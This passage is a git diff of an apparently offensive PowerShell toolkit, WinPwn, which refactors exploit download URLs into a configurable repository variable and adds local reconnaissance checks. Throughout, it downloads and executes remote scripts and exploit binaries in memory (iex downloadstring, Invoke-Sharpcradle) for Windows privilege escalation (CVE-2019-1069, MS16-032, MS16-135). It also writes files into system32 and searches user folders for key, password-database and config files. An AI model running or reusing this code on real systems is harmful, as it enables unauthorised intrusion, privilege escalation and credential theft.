+		Invoke-Sharpcradle -uri $S3cur3Th1sSh1t_repo/Creds/master/exeFiles/winexploits/SharpByebear.exe -argument1 "license.rtf 2"
+	}
 	Write-Host -ForegroundColor Yellow 'Click into the search bar on your lower left side'
 	Start-Sleep -Seconds 15
 }
 
 function CVE-2019-1069
 {
-	blocketw
-        iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Invoke-Sharpcradle/master/Invoke-Sharpcradle.ps1')
-    	$polaraction = Read-Host -Prompt 'Do you have a valid username and password for CVE-2019-1069?'
-	    if ($polaraction -eq "yes" -or $polaraction -eq "y" -or $polaraction -eq "Yes" -or $polaraction -eq "Y")
-	    {
-		    $username = Read-Host -Prompt 'Please enter the username'
-		    $password = Read-Host -Prompt 'Please enter the password'
-		    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-		    Invoke-Webrequest -Uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/schedsvc.dll -Outfile $currentPath\schedsvc.dll
-		    Invoke-Webrequest -Uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/schtasks.exe -Outfile $currentPath\schtasks.exe
-		    Invoke-Webrequest -Uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/test.job -Outfile $currentPath\test.job
+	
+	iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Invoke-Sharpcradle/master/Invoke-Sharpcradle.ps1')
+      $polaraction = Read-Host -Prompt 'Do you have a valid username and password for CVE-2019-1069?'
+      if ($polaraction -eq "yes" -or $polaraction -eq "y" -or $polaraction -eq "Yes" -or $polaraction -eq "Y")
+      {
+        $username = Read-Host -Prompt 'Please enter the username'
+        $password = Read-Host -Prompt 'Please enter the password'
+
+		if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+		{
+			Invoke-Webrequest -Uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/schedsvc.dll -Outfile $currentPath\schedsvc.dll
+			Invoke-Webrequest -Uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/schtasks.exe -Outfile $currentPath\schtasks.exe
+			Invoke-Webrequest -Uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/test.job -Outfile $currentPath\test.job
+		}
+		else
+		{
+			Invoke-Webrequest -Uri $S3cur3Th1sSh1t_repo/Creds/master/exeFiles/winexploits/schedsvc.dll -Outfile $currentPath\schedsvc.dll
+			Invoke-Webrequest -Uri $S3cur3Th1sSh1t_repo/Creds/master/exeFiles/winexploits/schtasks.exe -Outfile $currentPath\schtasks.exe
+			Invoke-Webrequest -Uri $S3cur3Th1sSh1t_repo/Creds/master/exeFiles/winexploits/test.job -Outfile $currentPath\test.job
+		}
 		
-		    if ([Environment]::Is64BitProcess)
-		    {
-			    Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/SharpPolarbear.exe -argument1 license.rtf $username $password
-			    Start-Sleep -Seconds 1.5
-			    Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/SharpPolarbear.exe -argument1 license.rtf $username $password
-		    }
-		    else
-		    {
-			    Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/SharpPolarbearx86.exe -argument1 license.rtf $username $password
-			    Start-Sleep -Seconds 1.5
-			    Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/SharpPolarbearx86.exe -argument1 license.rtf $username $password
-		    }
+        if ([Environment]::Is64BitProcess)
+        {
+   			if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+			{
+				Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/SharpPolarbear.exe -argument1 license.rtf $username $password
+				Start-Sleep -Seconds 1.5
+				Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/SharpPolarbear.exe -argument1 license.rtf $username $password
+			}
+			else
+			{
+				Invoke-Sharpcradle -uri $S3cur3Th1sSh1t_repo/Creds/master/exeFiles/winexploits/SharpPolarbear.exe -argument1 license.rtf $username $password
+				Start-Sleep -Seconds 1.5
+				Invoke-Sharpcradle -uri $S3cur3Th1sSh1t_repo/Creds/master/exeFiles/winexploits/SharpPolarbear.exe -argument1 license.rtf $username $password
+			}
+        }
+        else
+        {
+			if ($S3cur3Th1sSh1t_repo -eq "https://raw.githubusercontent.com/S3cur3Th1sSh1t")
+			{
+				Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/SharpPolarbearx86.exe -argument1 license.rtf $username $password
+				Start-Sleep -Seconds 1.5
+				Invoke-Sharpcradle -uri https://github.com/S3cur3Th1sSh1t/Creds/raw/master/exeFiles/winexploits/SharpPolarbearx86.exe -argument1 license.rtf $username $password
+			}
+			else
+			{
+				Invoke-Sharpcradle -uri $S3cur3Th1sSh1t_repo/Creds/master/exeFiles/winexploits/SharpPolarbearx86.exe -argument1 license.rtf $username $password
+				Start-Sleep -Seconds 1.5
+				Invoke-Sharpcradle -uri $S3cur3Th1sSh1t_repo/Creds/master/exeFiles/winexploits/SharpPolarbearx86.exe -argument1 license.rtf $username $password
+			}
+        }
 		
-		    move env:USERPROFILE\Appdata\Local\temp\license.rtf C:\windows\system32\license.rtf
-		    del .\schedsvc.dll
-		    del .\schtasks.exe
-		    del C:\windows\system32\tasks\test
-	    }
+        move env:USERPROFILE\Appdata\Local\temp\license.rtf C:\windows\system32\license.rtf
+        del .\schedsvc.dll
+        del .\schtasks.exe
+        del C:\windows\system32\tasks\test
+      }
 }
 
 function ms16-32
 {
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/ms16-32.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/ms16-32.ps1')
     Invoke-MS16-032
 }
 
 function ms16-135
 {
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/ms16-135.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/ms16-135.ps1')
 }
 
 function Localreconmodules
 {
-<#
+  <#
         .DESCRIPTION
         All local recon scripts are executed here.
         Author: @S3cur3Th1sSh1t
@@ -1068,7 +1331,8 @@ __        ___       ____
         Write-Host -ForegroundColor Green '7. Search for sensitive files on this local system (config files, rdp files, password files and more)! '
         Write-Host -ForegroundColor Green '8. Execute PSRecon or Get-ComputerDetails (powersploit)! '
         Write-Host -ForegroundColor Green '9. Search for any .NET binary file in a share! '
-        Write-Host -ForegroundColor Green '10. Exit. '
+	Write-Host -ForegroundColor Green '10. Search for vulnerable drivers (check against loldrivers.io)'
+        Write-Host -ForegroundColor Green '11. Go back '
         Write-Host "================ WinPwn ================"
         $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
 
@@ -1083,9 +1347,38 @@ __        ___       ____
              7{sensitivefiles}
              8{morerecon}
              9{dotnetsearch}
+	     10{vulnerabledrivers}
        }
     }
- While ($masterquestion -ne 10)
+  While ($masterquestion -ne 11)
+}
+
+function vulnerabledrivers
+{
+
+# Simple script to check drivers in C:\windows\system32\drivers against the loldrivers list
+# Author: Oddvar Moe - @oddvar.moe
+
+$drivers = get-childitem -Path c:\windows\system32\drivers
+$web_client = new-object system.net.webclient
+$loldrivers = $web_client.DownloadString("https://www.loldrivers.io/api/drivers.json") | ConvertFrom-Json
+
+Write-output("Checking {0} drivers in C:\windows\system32\drivers against loldrivers.io json file" -f $drivers.Count)
+foreach ($lol in $loldrivers.KnownVulnerableSamples)
+{
+    # Check for matching driver name
+    if($drivers.Name -contains $lol.Filename)
+    {
+        #CHECK HASH
+        $Hash = Get-FileHash -Path "c:\windows\system32\drivers\$($lol.Filename)"
+        if($lol.Sha256 -eq $Hash.Hash)
+        {
+            write-output("The drivername {0} is vulnerable with a matching SHA256 hash of {1}" -f $lol.Filename, $lol.SHA256)
+	    write-output("The drivername {0} is vulnerable with a matching SHA256 hash of {1}" -f $lol.Filename, $lol.SHA256) >> "$currentPath\Vulnerabilities\vulnerabledrivers.txt"
+        }
+    }
+}
+
 }
 
 function Generalrecon{
@@ -1094,45 +1387,83 @@ function Generalrecon{
     $consoleoutput,
     [Switch]
     $noninteractive   
-)
+  )
     if(!$consoleoutput){pathcheck}
     $currentPath = (Get-Item -Path ".\" -Verbose).FullName
 
     Write-Host -ForegroundColor Yellow 'Starting local Recon phase:'
     #Check for WSUS Updates over HTTP
-	Write-Host -ForegroundColor Yellow 'Checking for WSUS over http'
+  Write-Host -ForegroundColor Yellow 'Checking for WSUS over http'
     $UseWUServer = (Get-ItemProperty "HKLM:\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate\AU" -Name UseWUServer -ErrorAction SilentlyContinue).UseWUServer
     $WUServer = (Get-ItemProperty "HKLM:\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate" -Name WUServer -ErrorAction SilentlyContinue).WUServer
 
     if($UseWUServer -eq 1 -and $WUServer.ToLower().StartsWith("http://")) 
-	{
+  {
         Write-Host -ForegroundColor Yellow 'WSUS Server over HTTP detected, most likely all hosts in this domain can get fake-Updates!'
-	    if(!$consoleoutput){echo "Wsus over http detected! Fake Updates can be delivered here. $UseWUServer / $WUServer " >> "$currentPath\Vulnerabilities\WsusoverHTTP.txt"}else{echo "Wsus over http detected! Fake Updates can be delivered here. $UseWUServer / $WUServer "}
+      if(!$consoleoutput){echo "Wsus over http detected! Fake Updates can be delivered here. $UseWUServer / $WUServer " >> "$currentPath\Vulnerabilities\WsusoverHTTP.txt"}else{echo "Wsus over http detected! Fake Updates can be delivered here. $UseWUServer / $WUServer "}
     }
 
     #Check for SMB Signing
     Write-Host -ForegroundColor Yellow 'Check SMB-Signing for the local system'
-    iex (new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/PowershellScripts/Invoke-SMBNegotiate.ps1')
+    iex (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/Invoke-SMBNegotiate.ps1')
     if(!$consoleoutput){Invoke-SMBNegotiate -ComputerName localhost >> "$currentPath\Vulnerabilities\SMBSigningState.txt"}else{Write-Host -ForegroundColor red "SMB Signing State: ";Invoke-SMBNegotiate -ComputerName localhost}
+
+
+    #Check .NET Framework versions in use
+    $Lookup = @{
+    378389 = [version]'4.5'
+    378675 = [version]'4.5.1'
+    378758 = [version]'4.5.1'
+    379893 = [version]'4.5.2'
+    393295 = [version]'4.6'
+    393297 = [version]'4.6'
+    394254 = [version]'4.6.1'
+    394271 = [version]'4.6.1'
+    394802 = [version]'4.6.2'
+    394806 = [version]'4.6.2'
+    460798 = [version]'4.7'
+    460805 = [version]'4.7'
+    461308 = [version]'4.7.1'
+    461310 = [version]'4.7.1'
+    461808 = [version]'4.7.2'
+    461814 = [version]'4.7.2'
+    528040 = [version]'4.8'
+    528049 = [version]'4.8'
+    }
+
+    $Versions = Get-ChildItem 'HKLM:\SOFTWARE\Microsoft\NET Framework Setup\NDP' -Recurse |
+  Get-ItemProperty -name Version, Release -EA 0 |
+  Where-Object { $_.PSChildName -match '^(?!S)\p{L}'} |
+  Select-Object @{name = ".NET Framework"; expression = {$_.PSChildName}}, 
+  @{name = "Product"; expression = {$Lookup[$_.Release]}},Version, Release
+    
+    if(!$consoleoutput)
+    {
+        $Versions >> "$currentPath\LocalRecon\NetFrameworkVersionsInstalled.txt"
+    }
+    else
+    {
+        $Versions
+    }
 
     #Collecting usefull Informations
     if(!$consoleoutput){
         Write-Host -ForegroundColor Yellow 'Collecting local system Informations for later lookup, saving them to .\LocalRecon\'
         systeminfo >> "$currentPath\LocalRecon\systeminfo.txt"
         Write-Host -ForegroundColor Yellow 'Getting Patches'
-	    wmic qfe >> "$currentPath\LocalRecon\Patches.txt"
+      wmic qfe >> "$currentPath\LocalRecon\Patches.txt"
         wmic os get osarchitecture >> "$currentPath\LocalRecon\Architecture.txt"
-	    Write-Host -ForegroundColor Yellow 'Getting environment variables'
+      Write-Host -ForegroundColor Yellow 'Getting environment variables'
         Get-ChildItem Env: | ft Key,Value >> "$currentPath\LocalRecon\Environmentvariables.txt"
-	    Write-Host -ForegroundColor Yellow 'Getting connected drives'
+      Write-Host -ForegroundColor Yellow 'Getting connected drives'
         Get-PSDrive | where {$_.Provider -like "Microsoft.PowerShell.Core\FileSystem"}| ft Name,Root >> "$currentPath\LocalRecon\Drives.txt"
         Write-Host -ForegroundColor Yellow 'Getting current user Privileges'
-	    whoami /priv >> "$currentPath\LocalRecon\Privileges.txt"
+      whoami /priv >> "$currentPath\LocalRecon\Privileges.txt"
         Get-LocalUser | ft Name,Enabled,LastLogon >> "$currentPath\LocalRecon\LocalUsers.txt"
         Write-Host -ForegroundColor Yellow 'Getting local Accounts/Users + Password policy'
-	    net accounts >>  "$currentPath\LocalRecon\PasswordPolicy.txt"
+      net accounts >>  "$currentPath\LocalRecon\PasswordPolicy.txt"
         Get-LocalGroup | ft Name >> "$currentPath\LocalRecon\LocalGroups.txt"
-	    Write-Host -ForegroundColor Yellow 'Getting network interfaces, route information, Arp table'
+      Write-Host -ForegroundColor Yellow 'Getting network interfaces, route information, Arp table'
         Get-NetIPConfiguration | ft InterfaceAlias,InterfaceDescription,IPv4Address >> "$currentPath\LocalRecon\Networkinterfaces.txt"
         Get-DnsClientServerAddress -AddressFamily IPv4 | ft >> "$currentPath\LocalRecon\DNSServers.txt"
         Get-NetRoute -AddressFamily IPv4 | ft DestinationPrefix,NextHop,RouteMetric,ifIndex >> "$currentPath\LocalRecon\NetRoutes.txt"
@@ -1140,30 +1471,30 @@ function Generalrecon{
         netstat -ano >> "$currentPath\LocalRecon\ActiveConnections.txt"
         Get-ChildItem 'HKLM:\SOFTWARE\Microsoft\NET Framework Setup\NDP' -Recurse | Get-ItemProperty -Name Version, Release -ErrorAction 0 | where { $_.PSChildName -match '^(?!S)\p{L}'} | select PSChildName, Version, Release >> "$currentPath\LocalRecon\InstalledDotNetVersions"
         Write-Host -ForegroundColor Yellow 'Getting Shares'
-	    net share >> "$currentPath\LocalRecon\Networkshares.txt"
-	    Write-Host -ForegroundColor Yellow 'Getting hosts file content'
-	    get-content $env:windir\System32\drivers\etc\hosts | out-string  >> "$currentPath\LocalRecon\etc_Hosts_Content.txt"
-	    Get-ChildItem -Path HKLM:\Software\*\Shell\open\command\ >> "$currentPath\LocalRecon\Test_for_Argument_Injection.txt"
-	}
+      net share >> "$currentPath\LocalRecon\Networkshares.txt"
+      Write-Host -ForegroundColor Yellow 'Getting hosts file content'
+      get-content $env:windir\System32\drivers\etc\hosts | out-string  >> "$currentPath\LocalRecon\etc_Hosts_Content.txt"
+      Get-ChildItem -Path HKLM:\Software\*\Shell\open\command\ >> "$currentPath\LocalRecon\Test_for_Argument_Injection.txt"
+  }
     else
     {
         Write-Host -ForegroundColor Yellow '--------------> Collecting local system Informations for later lookup, saving them to .\LocalRecon\ ---------->'
         systeminfo 
         Write-Host -ForegroundColor Yellow '-------> Getting Patches'
-	    wmic qfe 
+      wmic qfe 
         wmic os get osarchitecture 
-	    Write-Host -ForegroundColor Yellow '-------> Getting environment variables'
+      Write-Host -ForegroundColor Yellow '-------> Getting environment variables'
         Get-ChildItem Env: | ft Key,Value 
-	    Write-Host -ForegroundColor Yellow '-------> Getting connected drives'
+      Write-Host -ForegroundColor Yellow '-------> Getting connected drives'
         Get-PSDrive | where {$_.Provider -like "Microsoft.PowerShell.Core\FileSystem"}| ft Name,Root 
         Write-Host -ForegroundColor Yellow '-------> Getting current user Privileges'
-	    whoami /priv 
+      whoami /priv 
         Write-Host -ForegroundColor Yellow '-------> Getting local user account information'
         Get-LocalUser | ft Name,Enabled,LastLogon
         Write-Host -ForegroundColor Yellow '-------> Getting local Accounts/Users + Password policy'
-	    net accounts
+      net accounts
         Get-LocalGroup | ft Name
-	    Write-Host -ForegroundColor Yellow '-------> Getting network interfaces, route information, Arp table'
+      Write-Host -ForegroundColor Yellow '-------> Getting network interfaces, route information, Arp table'
         Get-NetIPConfiguration | ft InterfaceAlias,InterfaceDescription,IPv4Address
         Get-DnsClientServerAddress -AddressFamily IPv4 | ft 
         Get-NetRoute -AddressFamily IPv4 | ft DestinationPrefix,NextHop,RouteMetric,ifIndex 
@@ -1171,113 +1502,113 @@ function Generalrecon{
         netstat -ano 
         Get-ChildItem 'HKLM:\SOFTWARE\Microsoft\NET Framework Setup\NDP' -Recurse | Get-ItemProperty -Name Version, Release -ErrorAction 0 | where { $_.PSChildName -match '^(?!S)\p{L}'} | select PSChildName, Version, Release 
         Write-Host -ForegroundColor Yellow '-------> Getting Shares'
-	    net share
-	    Write-Host -ForegroundColor Yellow '-------> Getting hosts file content'
-	    get-content $env:windir\System32\drivers\etc\hosts | out-string 
-	    Get-ChildItem -Path HKLM:\Software\*\Shell\open\command\ 
+      net share
+      Write-Host -ForegroundColor Yellow '-------> Getting hosts file content'
+      get-content $env:windir\System32\drivers\etc\hosts | out-string 
+      Get-ChildItem -Path HKLM:\Software\*\Shell\open\command\ 
     }
     #Stolen and integrated from 411Hall's JAWS
-	Write-Host -ForegroundColor Yellow 'Searching for files with Full Control and Modify Access'
-	Function Get-FireWallRule
-    	    {
-	    	Param ($Name, $Direction, $Enabled, $Protocol, $profile, $action, $grouping)
-    		$Rules=(New-object -comObject HNetCfg.FwPolicy2).rules
-    		If ($name)      {$rules= $rules | where-object {$_.name     -like $name}}
-    		If ($direction) {$rules= $rules | where-object {$_.direction  -eq $direction}}
-    		If ($Enabled)   {$rules= $rules | where-object {$_.Enabled    -eq $Enabled}}
-    		If ($protocol)  {$rules= $rules | where-object {$_.protocol   -eq $protocol}}
-    		If ($profile)   {$rules= $rules | where-object {$_.Profiles -bAND $profile}}
-    		If ($Action)    {$rules= $rules | where-object {$_.Action     -eq $Action}}
-    		If ($Grouping)  {$rules= $rules | where-object {$_.Grouping -like $Grouping}}
-    		$rules
-	    }
+  Write-Host -ForegroundColor Yellow 'Searching for files with Full Control and Modify Access'
+  Function Get-FireWallRule
+          {
+        Param ($Name, $Direction, $Enabled, $Protocol, $profile, $action, $grouping)
+        $Rules=(New-object -comObject HNetCfg.FwPolicy2).rules
+        If ($name)      {$rules= $rules | where-object {$_.name     -like $name}}
+        If ($direction) {$rules= $rules | where-object {$_.direction  -eq $direction}}
+        If ($Enabled)   {$rules= $rules | where-object {$_.Enabled    -eq $Enabled}}
+        If ($protocol)  {$rules= $rules | where-object {$_.protocol   -eq $protocol}}
+        If ($profile)   {$rules= $rules | where-object {$_.Profiles -bAND $profile}}
+        If ($Action)    {$rules= $rules | where-object {$_.Action     -eq $Action}}
+        If ($Grouping)  {$rules= $rules | where-object {$_.Grouping -like $Grouping}}
+        $rules
+      }
 	    
-	    if(!$consoleoutput){Get-firewallRule -enabled $true | sort direction,name | format-table -property Name,localPorts,direction | out-string -Width 4096 >> "$currentPath\LocalRecon\Firewall_Rules.txt"}else{Get-firewallRule -enabled $true | sort direction,name | format-table -property Name,localPorts,direction | out-string -Width 4096} 
+      if(!$consoleoutput){Get-firewallRule -enabled $true | sort direction,name | format-table -property Name,localPorts,direction | out-string -Width 4096 >> "$currentPath\LocalRecon\Firewall_Rules.txt"}else{Get-firewallRule -enabled $true | sort direction,name | format-table -property Name,localPorts,direction | out-string -Width 4096} 
 	    
-	    $output = " Files with Full Control and Modify Access`r`n"
-	    $output = $output +  "-----------------------------------------------------------`r`n"
-    	    $files = get-childitem C:\
-    	    foreach ($file in $files)
-	        {
-        	    try {
-            	    $output = $output +  (get-childitem "C:\$file" -include *.ps1,*.bat,*.com,*.vbs,*.txt,*.html,*.conf,*.rdp,.*inf,*.ini -recurse -EA SilentlyContinue | get-acl -EA SilentlyContinue | select path -expand access | 
-            	    where {$_.identityreference -notmatch "BUILTIN|NT AUTHORITY|EVERYONE|CREATOR OWNER|NT SERVICE"} | where {$_.filesystemrights -match "FullControl|Modify"} | 
-            	    ft @{Label="";Expression={Convert-Path $_.Path}}  -hidetableheaders -autosize | out-string -Width 4096)
-            	    }
-        	        catch{$output = $output +   "`nFailed to read more files`r`n"}
+      $output = " Files with Full Control and Modify Access`r`n"
+      $output = $output +  "-----------------------------------------------------------`r`n"
+          $files = get-childitem C:\
+          foreach ($file in $files)
+          {
+              try {
+                  $output = $output +  (get-childitem "C:\$file" -include *.ps1,*.bat,*.com,*.vbs,*.txt,*.html,*.conf,*.rdp,.*inf,*.ini -recurse -EA SilentlyContinue | get-acl -EA SilentlyContinue | select path -expand access | 
+                  where {$_.identityreference -notmatch "BUILTIN|NT AUTHORITY|EVERYONE|CREATOR OWNER|NT SERVICE"} | where {$_.filesystemrights -match "FullControl|Modify"} | 
+                  ft @{Label="";Expression={Convert-Path $_.Path}}  -hidetableheaders -autosize | out-string -Width 4096)
+                  }
+                  catch{$output = $output +   "`nFailed to read more files`r`n"}
             }
-	    Write-Host -ForegroundColor Yellow 'Searching for folders with Full Control and Modify Access'
-	    $output = $output +  "-----------------------------------------------------------`r`n"
-    	    $output = $output +  " Folders with Full Control and Modify Access`r`n"
-    	    $output = $output +  "-----------------------------------------------------------`r`n"
-    	    $folders = get-childitem C:\
-    	    foreach ($folder in $folders)
-	        {
-        	    try 
-		        {
-            		$output = $output +  (Get-ChildItem -Recurse "C:\$folder" -EA SilentlyContinue | ?{ $_.PSIsContainer} | get-acl  | select path -expand access |  
-            		where {$_.identityreference -notmatch "BUILTIN|NT AUTHORITY|CREATOR OWNER|NT SERVICE"}  | where {$_.filesystemrights -match "FullControl|Modify"} | 
-            		select path,filesystemrights,IdentityReference |  ft @{Label="";Expression={Convert-Path $_.Path}}  -hidetableheaders -autosize | out-string -Width 4096)
-             	}
+      Write-Host -ForegroundColor Yellow 'Searching for folders with Full Control and Modify Access'
+      $output = $output +  "-----------------------------------------------------------`r`n"
+          $output = $output +  " Folders with Full Control and Modify Access`r`n"
+          $output = $output +  "-----------------------------------------------------------`r`n"
+          $folders = get-childitem C:\
+          foreach ($folder in $folders)
+          {
+              try 
+            {
+                $output = $output +  (Get-ChildItem -Recurse "C:\$folder" -EA SilentlyContinue | ?{ $_.PSIsContainer} | get-acl  | select path -expand access |  
+                where {$_.identityreference -notmatch "BUILTIN|NT AUTHORITY|CREATOR OWNER|NT SERVICE"}  | where {$_.filesystemrights -match "FullControl|Modify"} | 
+                select path,filesystemrights,IdentityReference |  ft @{Label="";Expression={Convert-Path $_.Path}}  -hidetableheaders -autosize | out-string -Width 4096)
+              }
             catch 
-	        {
-            	$output = $output +  "`nFailed to read more folders`r`n"
+          {
+              $output = $output +  "`nFailed to read more folders`r`n"
             }
             }
-	    if(!$consoleoutput){$output >> "$currentPath\LocalRecon\Files_and_Folders_with_Full_Modify_Access.txt"}else{Write-Host "------->JAWS Recon";$output}
+      if(!$consoleoutput){$output >> "$currentPath\LocalRecon\Files_and_Folders_with_Full_Modify_Access.txt"}else{Write-Host "------->JAWS Recon";$output}
 	    
-	 Write-Host -ForegroundColor Yellow '-------> Checking for potential sensitive user files'
-	 if(!$consoleoutput){get-childitem "C:\Users\" -recurse -Include *.zip,*.rar,*.7z,*.gz,*.conf,*.rdp,*.kdbx,*.crt,*.pem,*.ppk,*.txt,*.xml,*.vnc.*.ini,*.vbs,*.bat,*.ps1,*.cmd -EA SilentlyContinue | %{$_.FullName } | out-string >> "$currentPath\LocalRecon\Potential_Sensitive_User_Files.txt"}else{get-childitem "C:\Users\" -recurse -Include *.zip,*.rar,*.7z,*.gz,*.conf,*.rdp,*.kdbx,*.crt,*.pem,*.ppk,*.txt,*.xml,*.vnc.*.ini,*.vbs,*.bat,*.ps1,*.cmd -EA SilentlyContinue | %{$_.FullName } | out-string} 
+   Write-Host -ForegroundColor Yellow '-------> Checking for potential sensitive user files'
+   if(!$consoleoutput){get-childitem "C:\Users\" -recurse -Include *.zip,*.rar,*.7z,*.gz,*.conf,*.rdp,*.kdbx,*.crt,*.pem,*.ppk,*.txt,*.xml,*.vnc.*.ini,*.vbs,*.bat,*.ps1,*.cmd -EA SilentlyContinue | %{$_.FullName } | out-string >> "$currentPath\LocalRecon\Potential_Sensitive_User_Files.txt"}else{get-childitem "C:\Users\" -recurse -Include *.zip,*.rar,*.7z,*.gz,*.conf,*.rdp,*.kdbx,*.crt,*.pem,*.ppk,*.txt,*.xml,*.vnc.*.ini,*.vbs,*.bat,*.ps1,*.cmd -EA SilentlyContinue | %{$_.FullName } | out-string} 
 	 
-	 Write-Host -ForegroundColor Yellow '-------> Checking AlwaysInstallElevated'
-	 $HKLM = "HKLM:\SOFTWARE\Policies\Microsoft\Windows\Installer"
+   Write-Host -ForegroundColor Yellow '-------> Checking AlwaysInstallElevated'
+   $HKLM = "HKLM:\SOFTWARE\Policies\Microsoft\Windows\Installer"
      $HKCU =  "HKCU:\SOFTWARE\Policies\Microsoft\Windows\Installer"
      if (($HKLM | test-path) -eq "True") 
      {
          if (((Get-ItemProperty -Path $HKLM -Name AlwaysInstallElevated).AlwaysInstallElevated) -eq 1)
          {
-        		if(!$consoleoutput){echo "AlwaysInstallElevated enabled on this host!" >> "$currentPath\Vulnerabilities\AlwaysInstallElevatedactive.txt"}else{Write-Host -ForegroundColor Red "AlwaysInstallElevated enabled on this host!"}
+            if(!$consoleoutput){echo "AlwaysInstallElevated enabled on this host!" >> "$currentPath\Vulnerabilities\AlwaysInstallElevatedactive.txt"}else{Write-Host -ForegroundColor Red "AlwaysInstallElevated enabled on this host!"}
          }
      }
      if (($HKCU | test-path) -eq "True") 
      {
          if (((Get-ItemProperty -Path $HKLM -Name AlwaysInstallElevated).AlwaysInstallElevated) -eq 1)
          {
-        		if(!$consoleoutput){echo "AlwaysInstallElevated enabled on this host!" >> "$currentPath\Vulnerabilities\AlwaysInstallElevatedactive.txt"}else{Write-Host -ForegroundColor Red "AlwaysInstallElevated enabled on this host!"}
+            if(!$consoleoutput){echo "AlwaysInstallElevated enabled on this host!" >> "$currentPath\Vulnerabilities\AlwaysInstallElevatedactive.txt"}else{Write-Host -ForegroundColor Red "AlwaysInstallElevated enabled on this host!"}
          }
      }
-	 Write-Host -ForegroundColor Yellow '-------> Checking if Netbios is active'
-	 $EnabledNics= @(gwmi -query "select * from win32_networkadapterconfiguration where IPEnabled='true'")
+   Write-Host -ForegroundColor Yellow '-------> Checking if Netbios is active'
+   $EnabledNics= @(gwmi -query "select * from win32_networkadapterconfiguration where IPEnabled='true'")
 
-	 $OutputObj = @()
+   $OutputObj = @()
          foreach ($Network in $EnabledNics) 
-	     {
-	 	    If($network.tcpipnetbiosoptions) 
-	 	    {	
-	 		    $netbiosEnabled = [bool]$network
-	       if ($netbiosEnabled){Write-Host 'Netbios is active, vulnerability found.'; echo "Netbios Active, check localrecon folder for network interface Info" >> "$currentPath\Vulnerabilities\NetbiosActive.txt"}
-	 	    }
-	 	    $nic = gwmi win32_networkadapter | where {$_.index -match $network.index}
-	 	    $OutputObj  += @{
-	 		Nic = $nic.netconnectionid
- 	 		NetBiosEnabled = $netbiosEnabled
-	 	}
-	 }
-	 $out = $OutputObj | % { new-object PSObject -Property $_} | select Nic, NetBiosEnabled| ft -auto
-	 if(!$consoleoutput){$out >> "$currentPath\LocalRecon\NetbiosInterfaceInfo.txt"}else{$out}
+       {
+        If($network.tcpipnetbiosoptions) 
+        {	
+          $netbiosEnabled = [bool]$network
+         if ($netbiosEnabled){Write-Host 'Netbios is active, vulnerability found.'; echo "Netbios Active, check localrecon folder for network interface Info" >> "$currentPath\Vulnerabilities\NetbiosActive.txt"}
+        }
+        $nic = gwmi win32_networkadapter | where {$_.index -match $network.index}
+        $OutputObj  += @{
+      Nic = $nic.netconnectionid
+      NetBiosEnabled = $netbiosEnabled
+    }
+   }
+   $out = $OutputObj | % { new-object PSObject -Property $_} | select Nic, NetBiosEnabled| ft -auto
+   if(!$consoleoutput){$out >> "$currentPath\LocalRecon\NetbiosInterfaceInfo.txt"}else{$out}
 	    
-	 Write-Host -ForegroundColor Yellow '-------> Checking if IPv6 is active (mitm6 attacks)'
-	 $IPV6 = $false
-	 $arrInterfaces = (Get-WmiObject -class Win32_NetworkAdapterConfiguration -filter "ipenabled = TRUE").IPAddress
-	 foreach ($i in $arrInterfaces) {$IPV6 = $IPV6 -or $i.contains(":")}
-	 if(!$consoleoutput){if ($IPV6){Write-Host 'IPv6 enabled, thats another vulnerability (mitm6)'; echo "IPv6 enabled, check all interfaces for the specific NIC" >> "$currentPath\Vulnerabilities\IPv6_Enabled.txt" }}else{if ($IPV6){Write-Host 'IPv6 enabled, thats another vulnerability (mitm6)'; echo "IPv6 enabled, check all interfaces for the specific NIC"}
+   Write-Host -ForegroundColor Yellow '-------> Checking if IPv6 is active (mitm6 attacks)'
+   $IPV6 = $false
+   $arrInterfaces = (Get-WmiObject -class Win32_NetworkAdapterConfiguration -filter "ipenabled = TRUE").IPAddress
+   foreach ($i in $arrInterfaces) {$IPV6 = $IPV6 -or $i.contains(":")}
